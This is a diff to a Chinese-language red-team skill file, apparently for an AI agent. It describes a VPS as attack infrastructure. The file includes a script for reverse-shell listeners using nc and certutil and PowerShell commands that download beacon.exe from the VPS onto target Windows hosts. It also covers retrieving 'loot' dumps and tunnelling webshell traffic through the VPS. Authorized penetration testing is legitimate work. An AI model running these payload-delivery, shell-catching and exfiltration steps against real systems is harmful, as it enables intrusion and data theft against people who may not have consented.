@@ -25,12 +25,17 @@ enabled: true
 ```
 主机    : <你的VPS_IP>（腾讯云，Ubuntu 24.04，2C2G，主机名 <VPS 主机名>）
 用户    : ubuntu（sudo 免密）
-私钥    : ~/.dsh/redteam/toolkit/vps/id_rsa          ← 权限 600，不要复制进仓库/聊天
+私钥    : $DSH_HOME/redteam/toolkit/vps/id_rsa          ← 权限 600，不要复制进仓库/聊天
 可用端口: 9000-9999                                   ← 云安全组只放了这一段
-工具脚本: ~/.dsh/redteam/toolkit/vps/vps.sh
+工具脚本: $DSH_HOME/redteam/toolkit/vps/vps.sh
 ```
 
 **密钥纪律**：私钥只在上面这个路径。任何情况下不要把私钥内容写进技能文件、报告、仓库或对话。
+
+> 没有私钥只有密码时：在 `$DSH_HOME/.env` 配 `REDTEAM_VPS_PASS`（需本机 `apt install sshpass`），
+> 本技能所有 `ssh -i …` / `scp -i …` 命令改为 `sshpass -p "$REDTEAM_VPS_PASS" ssh …`（去掉 `-i` 参数）。
+> SSH 是非标端口时：`.env` 里配 `REDTEAM_VPS_PORT`（默认 22），`ssh` 加 `-p "$REDTEAM_VPS_PORT"`、
+> `scp` 加 `-P "$REDTEAM_VPS_PORT"`；HOST 里**不要**带端口（它还要拼 `http://$REDTEAM_VPS_HOST:9100/` 这类地址）。
 
 已长期占用的端口：**9001 / 9007 / 9009（还有其他 9008 等临时服务）**，另有 tmux 会话 `cap / sh / up / www`。
 **这些不是本次演练的，不要 kill、不要覆盖。**
@@ -38,7 +43,7 @@ enabled: true
 ## 快速开始
 
 ```bash
-VPS=~/.dsh/redteam/toolkit/vps/vps.sh
+VPS=$DSH_HOME/redteam/toolkit/vps/vps.sh
 
 $VPS status                 # 看 VPS 状态、剩余端口、现有会话
 $VPS listen                 # 自动挑一个空闲端口开监听（也可 $VPS listen 9000）
@@ -48,7 +53,7 @@ $VPS read 9000 60                  # 读回输出
 $VPS kill 9000                     # 用完必须清理
 ```
 
-`listen` 用 tmux + rlwrap + **自动重听循环**：连接断了会自动重新监听，适合反复触发。
+`listen` 用 tmux + `nc -lvnp` 的 **自动重听循环**（断线 3s 后重听）：连接断了会自动重新监听，适合反复触发。
 
 ## 工具用法（vps.sh）
 
@@ -141,7 +146,7 @@ certutil -urlcache -split -f http://<你的VPS_IP>:9100/beacon.exe C:\Windows\Te
 powershell -c "iwr http://<你的VPS_IP>:9100/beacon.exe -OutFile C:\Windows\Temp\a.exe"
 ```
 
-**取回战利品**：`$VPS get /home/ubuntu/rt/loot/dump.zip ~/.dsh/redteam/engagements/<靶标>/runs/`
+**取回战利品**：`$VPS get /home/ubuntu/rt/loot/dump.zip runs/`
 
 ## 反向隧道与中转
 
@@ -182,6 +187,7 @@ WebShell 场景配合技能 `suo5-tunnel`：把 suo5 客户端放本机，服务
 ## 与其他技能的关系
 
 - `suo5-tunnel`：WebShell → SOCKS5 隧道，出口可以走本 VPS
-- `webshell-toolkit`：冰蝎/哥斯拉/蚁剑，拿到 WebShell 后的管理
+- `webshell-toolkit`：哥斯拉 MCP，拿到 WebShell 后的生成、上线与管理
+- `shell-handler`：会话维持与载荷投递的**通用**做法（本文只讲 VPS 侧的落地、监听段与端口编排）
 - `cn-proxy-pool`：需要国内出口 IP 时叠加代理（不要改动本机网络配置）
-- `active-scan` / `fofa-recon`：内网可达后继续测绘
+- `active-scan` / `gogo-scan`：内网可达后继续扫描（外网资产面用 `fofa-recon` 等测绘技能）
